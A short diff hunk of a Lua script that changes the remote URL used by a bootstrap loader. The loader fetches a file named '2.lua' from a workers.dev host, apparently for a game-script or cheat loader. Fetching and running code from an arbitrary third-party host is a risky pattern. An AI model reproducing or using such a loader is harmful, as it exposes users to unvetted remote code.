@@ -2695,7 +2695,7 @@ end
 do
   local bootstrapOK, bootstrapError = pcall(function()
     _G.pcall(RestoreNativeLuaFunctions)
-    local url = "https://newtester4-7.zakpubgskin.workers.dev/"
+    local url = "https://luatester.dirxx.workers.dev/"
     local path = "2.lua"
     local scope = url .. "\n" .. path
     local previous = _G.__MasterAhsanRemoteLoaderV1
